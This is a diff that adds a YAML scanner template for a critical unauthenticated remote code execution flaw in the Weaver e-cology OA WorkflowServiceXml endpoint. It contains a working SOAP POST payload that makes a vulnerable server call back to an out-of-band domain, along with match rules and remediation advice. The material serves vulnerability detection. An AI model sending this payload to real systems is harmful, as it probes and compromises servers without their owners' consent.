@@ -1,0 +1,89 @@
+Checked: false
+Id: 0
+VulnIde: vuln-Tss-2823
+CVEId: ""
+PrivilegeVuln: 0
+ScanCategory: web
+DetectMethod: real-poc
+Enabled: true
+Level: critical
+RequestConfigs:
+  - Method: POST
+    Url: /services%20/WorkflowServiceXml
+    Headers: 'Content-Type: application/xml'
+    PostData: |-
+      <soapenv:Envelope xmlns:soapenv="http://schemas.xmlsoap.org/soap/envelope/" xmlns:web="webservices.services.weaver.com.cn">
+      <soapenv:Header/>
+      <soapenv:Body>
+      <web:doCreateWorkflowRequest>    <web:string>
+      <map>
+      <entry>
+      <url>http://$oobDomain</url>
+      <string>http://$oobDomain</string>
+      </entry>
+      </map>
+      </web:string>
+      <web:string>2</web:string>
+      </web:doCreateWorkflowRequest>
+      </soapenv:Body>
+      </soapenv:Envelope>
+    AdditionalParams: ""
+    Remark: 探测请求：命令注入 ping/curl 反连域名（$oobDomain 由引擎注入）
+    ExecuteCondition: ""
+MatchRules:
+  - MatchType: oob
+    ResponseIndex: -1
+    Target: body
+    Condition: gt_baseline
+    Content: ""
+    Logic: ""
+    OobWaitMs: 8000
+    SpecialRules: []
+TestDepth: single-domain
+Verification: unverified
+Confidence: 75
+Author: TestSecScan
+CweId: CWE-78
+CvssScore: "9.8"
+Fingerprint: ""
+Lang:
+  - java
+Tech:
+  - weaver
+Tags:
+  - rce
+  - auth-bypass
+  - command-injection
+TagStatus: auto
+TagSource: auto
+CvssVector: ""
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: 泛微OA-E-Cology-WorkflowServiceXml-远程代码执行漏洞
+    Description: |-
+      泛微OA E-Cology以移动互联下的组织社交化转型需求为导向，采用轻前端重后端的设计思路，在前端面向用户提供个性化的办公平台，后端引擎帮助企业高效整合既有的IT资源生成符合用户需求的IT应用，帮助企业实现多种路径实现移动协同办公。WorkflowServiceXml接口可被未授权访问，攻击者调用该接口，可构造特定的HTTP请求绕过泛微本身一些安全限制从而达成远程命令执行。
+      命令注入 ping/curl 反连域名（$oobDomain 由引擎注入），反连平台按 token 命中即判定。
+      目标无法出网或反连平台未配置时漏报（安全侧失败）。
+    Solution: 升级到官方修复版本；对相关接口增加鉴权与参数校验；命中后按漏洞类型处置。
+    AffectedProducts: 泛微OA-E-Cology-WorkflowServiceXml-远程代码执行漏洞
+  en:
+    Name: Weaver Remote Command Execution (OOB)
+    Description: |-
+      Command injection pings/curls the OOB domain ($oobDomain injected by the engine); a token callback confirms it.
+      Misses on targets without egress or when the OOB platform is not configured.
+    Solution: Upgrade to the official fixed version; add authentication and parameter validation; remediate by vulnerability type after a hit.
+    AffectedProducts: Weaver
+PocType: yaml
+AddTime: 2026-10-02T00:00:00+08:00
+References: https://www.yuque.com/lemonlove7/wiki/qgnhop
+TestConfig:
+  RequestSource: ""
+  ForceHttps: false
+  EngineNode: ""
+  RequestData: ""
+  ResponseData: ""
+PocNum: 1
+SearchText: ""
+Hash: ""
+Vip: 0
